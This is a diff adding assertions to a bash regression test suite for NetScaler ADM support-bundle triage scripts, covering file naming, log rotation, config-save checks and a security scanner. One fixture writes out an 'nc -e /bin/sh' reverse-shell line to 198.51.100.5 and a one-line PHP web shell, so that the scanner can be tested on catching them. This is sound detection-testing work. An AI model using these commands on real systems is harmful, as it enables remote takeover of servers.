@@ -446,7 +446,7 @@ EOF
     fi
 
     bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$ADV_DIR' && nsdeep -a -q" </dev/null >/dev/null 2>&1
-    if [ -f "$ADV_DIR/customer_alpha_triage/00_cross_bundle_match.txt" ] && [ -d "$ADV_DIR/customer_alpha_triage/Console-10.20.1.40-25Dec2026" ] && [ -d "$ADV_DIR/customer_alpha_triage/Agent-10.20.1.50-25Dec2026_10_00_00" ]; then
+    if [ -f "$ADV_DIR/customer_alpha_triage/customer_alpha_00_cross_bundle_match.txt" ] && [ -d "$ADV_DIR/customer_alpha_triage/Console-10.20.1.40-25Dec2026" ] && [ -d "$ADV_DIR/customer_alpha_triage/Agent-10.20.1.50-25Dec2026_10_00_00" ]; then
         echo "[PASS] [ADV-NONNUMERIC-ROUTE] Non-numeric case root routed all nodes + 00_cross_bundle_match.txt into customer_alpha_triage/."
         PASS=$((PASS + 1))
     else
@@ -454,9 +454,9 @@ EOF
         FAIL=$((FAIL + 1))
     fi
 
-    adm_log04="$ADV_DIR/customer_alpha_triage/Console-10.20.1.40-25Dec2026/04_recent_logs.txt"
-    agt_log04="$ADV_DIR/customer_alpha_triage/Agent-10.20.1.50-25Dec2026_10_00_00/04_recent_logs.txt"
-    mpx_log04="$ADV_DIR/customer_alpha_triage/P-10.20.1.10-25Dec2026_10_00/04_recent_logs.txt"
+    adm_log04="$ADV_DIR/customer_alpha_triage/Console-10.20.1.40-25Dec2026/customer_alpha_Console-10.20.1.40-25Dec2026_04_recent_logs.txt"
+    agt_log04="$ADV_DIR/customer_alpha_triage/Agent-10.20.1.50-25Dec2026_10_00_00/customer_alpha_Agent-10.20.1.50-25Dec2026_10_00_00_04_recent_logs.txt"
+    mpx_log04="$ADV_DIR/customer_alpha_triage/P-10.20.1.10-25Dec2026_10_00/customer_alpha_P-10.20.1.10-25Dec2026_10_00_04_recent_logs.txt"
     if grep -q "remaining connection slots" "$adm_log04" 2>/dev/null && grep -q "CVE-2025-7777" "$adm_log04" 2>/dev/null && grep -q "python rotated log hit" "$agt_log04" 2>/dev/null && grep -q "appflow decoder drop" "$agt_log04" 2>/dev/null; then
         echo "[PASS] [ADV-DATED-PY-AF-LOGS] 04_recent_logs.txt captured dated postgres, cve_upgrade, .1.gz Python & AppFlow logs."
         PASS=$((PASS + 1))
@@ -623,6 +623,112 @@ EOF
         PASS=$((PASS + 1))
     else
         echo "[FAIL] [ADV-CON-TRIAGE-DU] nstriage Branch B did not sort PostgreSQL disk_usage.txt!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 21: mpshealth zero-postgres-idle must NOT throw bash integer expression expected
+    NO_PG_AGT="$TMP_BASE/nopg_case/NetScaler_ADM_Agent_cloud_10.40.1.50_26Dec2026_10_00_00"
+    mkdir -p "$NO_PG_AGT"/{mps,mpsconfig/.lmp,shell,var/mps/log,var/sdc/log}
+    echo "14.1" > "$NO_PG_AGT/mps/version.conf"
+    touch "$NO_PG_AGT/mpsconfig/.lmp/agent"
+    echo "root 100 0.0 0.5 /var/python/bin/gunicorn" > "$NO_PG_AGT/shell/ps-aluxwr.out"
+    echo "root 101 0.0 0.1 /var/mastools/bin/mastools_monit.sh" >> "$NO_PG_AGT/shell/ps-aluxwr.out"
+    echo "sh: /mps/db_table_size: not found" > "$NO_PG_AGT/shell/disk_usage.txt"
+    printf '2026-12-26 10:00:00 [INFO] CPU=12.4%% RAM=44.1%% health ok\n2026-12-26 10:05:00 [ERROR] self-heal restart triggered\n' > "$NO_PG_AGT/var/mps/log/agent_self_healing.log"
+
+    out_nopg=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && mpshealth" </dev/null 2>&1)
+    if ! echo "$out_nopg" | grep -q "integer expression expected" && echo "$out_nopg" | grep -q "N/A (not collected"; then
+        echo "[PASS] [ADV-AGT-INT-DU] mpshealth produced zero integer errors & cleanly handled missing db_table_size."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-AGT-INT-DU] mpshealth threw integer error or raw db_table_size not found!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 22: _ns_list_rotated_logs skips .0.gz when .0 already exists (no 2x duplicate scan)
+    DUP_DIR="$TMP_BASE/dup_rot_test"
+    mkdir -p "$DUP_DIR"
+    echo "a" > "$DUP_DIR/ns.log"
+    echo "b" > "$DUP_DIR/ns.log.0"
+    echo "b" | gzip -c > "$DUP_DIR/ns.log.0.gz"
+    rot_cnt=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; _ns_list_rotated_logs '$DUP_DIR' 'ns.log' 5 | wc -l | tr -d ' '" </dev/null 2>/dev/null)
+    if [ "$rot_cnt" = "2" ]; then
+        echo "[PASS] [ADV-ROT-NODUP] _ns_list_rotated_logs skipped ns.log.0.gz when ns.log.0 existed (count=2)."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-ROT-NODUP] _ns_list_rotated_logs double-counted .0 and .0.gz (count=$rot_cnt)!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 23: nsdiff -q treats Last Config Saved (18:32:26) >= Last Config Changed (18:32:25) as OK (rc=0)
+    SAV_OK="$TMP_BASE/saved_ok_case/collector_P_10.40.1.10_26Dec2026_10_00"
+    mkdir -p "$SAV_OK"/{nsconfig,shell,var/log}
+    printf "#NS14.1 Build 66.62\nset ns config -IPAddress 10.40.1.10\n" > "$SAV_OK/nsconfig/ns.conf"
+    printf "#NS14.1 Build 66.62\nset ns config -IPAddress 10.40.1.10\nset ssl parameter -defaultProfile ENABLED\n" > "$SAV_OK/shell/ns_running_config.conf"
+    printf "exec: show ns info\n    Last Config Changed Time: Fri Dec 25 18:32:25 2026\n    Last Config Saved Time: Fri Dec 25 18:32:26 2026\n" > "$SAV_OK/shell/showcmds.txt"
+    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nsdiff -q >/dev/null" </dev/null 2>/dev/null
+    if [ $? -eq 0 ]; then
+        echo "[PASS] [ADV-NSDIFF-SAVEDGT] nsdiff -q treated Saved (18:32:26) >= Changed (18:32:25) as OK (rc=0)."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-NSDIFF-SAVEDGT] nsdiff -q falsely flagged Saved 1s after Changed as unsaved drift!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 24: nssec v2 whitelists gunicorn/mastools_monit.sh AND catches real reverse shell + webshell
+    out_sec_clean=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nssec" </dev/null 2>&1)
+    if echo "$out_sec_clean" | grep -q "NSSEC VERDICT: ALL CLEAR" && ! echo "$out_sec_clean" | grep -q "gunicorn"; then
+        echo "[PASS] [ADV-NSSEC-WL] nssec v2 whitelisted gunicorn & mastools_monit.sh cleanly."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-NSSEC-WL] nssec v2 falsely flagged whitelisted Agent binaries!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 25: nssec v2 flags real attacker IOCs (nc -e reverse shell + LogonPoint webshell)
+    IOC_ADC="$TMP_BASE/ioc_case/collector_P_10.40.1.11_26Dec2026_10_00"
+    mkdir -p "$IOC_ADC"/{nsconfig,shell,var/log,netscaler/logon/LogonPoint}
+    echo "#NS14.1 Build 66.62" > "$IOC_ADC/nsconfig/ns.conf"
+    echo "root 999 0.0 0.1 nc -e /bin/sh 198.51.100.5 4444" > "$IOC_ADC/shell/ps-aluxHwr.out"
+    echo "<?php system(\$_GET['c']); ?>" > "$IOC_ADC/netscaler/logon/LogonPoint/shell.php"
+    out_sec_ioc=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$IOC_ADC' && nssec" </dev/null 2>&1)
+    if echo "$out_sec_ioc" | grep -q "NSSEC VERDICT: REVIEW REQUIRED" && echo "$out_sec_ioc" | grep -q "nc -e" && echo "$out_sec_ioc" | grep -q "shell.php"; then
+        echo "[PASS] [ADV-NSSEC-IOC] nssec v2 caught real reverse shell (nc -e) & LogonPoint webshell (shell.php)."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-NSSEC-IOC] nssec v2 missed reverse shell or LogonPoint webshell!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 26: Monitor Flaps ignores ns_cleanup & telemetry_orchestrator.py in notice.log
+    echo "Dec 26 10:00:00 ns ns_cleanup: service cleanup UP" > "$SAV_OK/var/log/notice.log"
+    echo "Dec 26 10:01:00 ns telemetry_orchestrator.py: monitor DOWN" >> "$SAV_OK/var/log/notice.log"
+    out_mon_clean=$(bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$SAV_OK' && nstriage -q" </dev/null 2>&1)
+    if ! echo "$out_mon_clean" | grep -qE "ns_cleanup|telemetry_orchestrator"; then
+        echo "[PASS] [ADV-MON-TIGHT] nstriage Monitor Flaps excluded ns_cleanup & telemetry_orchestrator.py."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-MON-TIGHT] nstriage Monitor Flaps leaked ns_cleanup or telemetry_orchestrator.py!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 27: agent_self_healing.log excludes [INFO] CPU/RAM spam in nsdeep 04_recent_logs
+    bash -i -c "_NS_QUIET_LOAD=1 source '$TARGET_LOADER' >/dev/null 2>&1; cd '$NO_PG_AGT' && nsdeep -q" </dev/null >/dev/null 2>&1
+    ash_log04=$(find "$TMP_BASE/nopg_case" -name "*_04_recent_logs.txt" 2>/dev/null | head -n 1)
+    if [ -s "$ash_log04" ] && grep -q "self-heal restart triggered" "$ash_log04" && ! grep -q "CPU=12.4%" "$ash_log04"; then
+        echo "[PASS] [ADV-ASH-NOINFO] agent_self_healing.log excluded [INFO] CPU/RAM spam & kept [ERROR]."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-ASH-NOINFO] agent_self_healing.log leaked [INFO] spam or missed [ERROR]!"
+        FAIL=$((FAIL + 1))
+    fi
+
+    # Assert 28: Smart filename prefixing verified on numeric case root (101999999_<Node>_01..04)
+    if [ -f "$CASE_DIR/101999999_triage/101999999_00_cross_bundle_match.txt" ] && [ -f "$CASE_DIR/101999999_triage/P-10.10.1.10-24Dec2026_12_00/101999999_P-10.10.1.10-24Dec2026_12_00_01_nstriage_report.txt" ]; then
+        echo "[PASS] [ADV-SMART-NAMES] Smart <CASE>_<Node>_01..05 filename prefixing verified."
+        PASS=$((PASS + 1))
+    else
+        echo "[FAIL] [ADV-SMART-NAMES] Smart filename prefixing missing!"
         FAIL=$((FAIL + 1))
     fi
 
